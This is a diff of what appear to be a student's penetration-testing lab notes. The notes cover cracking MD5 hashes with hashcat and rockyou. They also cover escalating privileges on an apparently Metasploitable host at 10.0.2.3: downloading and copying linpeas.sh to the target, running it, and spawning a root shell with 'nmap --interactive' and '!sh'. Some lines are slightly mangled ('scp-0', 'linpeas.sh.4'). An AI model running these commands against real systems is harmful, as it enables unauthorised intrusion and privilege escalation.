@@ -46,16 +46,24 @@ hashcat -m 0 -a 0 hash.txt /usr/share/wordlists/rockyou.txt
 hashcat -m 0 --show hash.txt
 
 exp-8
-msfconsole
-wget http://github.com/carlospolop/PEASS-ng/releases/latest/download/linpeas.sh
-python3 -m http.server 8000
-2nd
-wget http://10.0.2.3(meta ip):8000/linpeas.sh
-chmod +x linpeas.sh
-./linpeas.sh
+first terminal
+ssh \
+-o KexAlgorithms=+diffie-hellman-group1-sha1 \
+-o HostKeyAlgorithms=+ssh-rsa \
+-o PubkeyAcceptedAlgorithms=+ssh-rsa \
+msfadmin@10.0.2.3
+@
+chmod +x linpeas.sh.4
+./linpeas.sh.4
 nmap --interactive
 !sh
 whoami
+second terminal
+wget https://github.com/carlospolop/PEASS-ng/releases/latest/download/linpeas.sh
+scp-0 \
+-o HostKeyAlgorithms=+ssh-rsa \
+-o KexAlgorithms=+diffie-hellman-group1-sha1 \
+linpeas.sh.4 msfadmin@10.0.2.3:/home/msfadmin
 
 exp-9
 sudo apt install -y docker.io
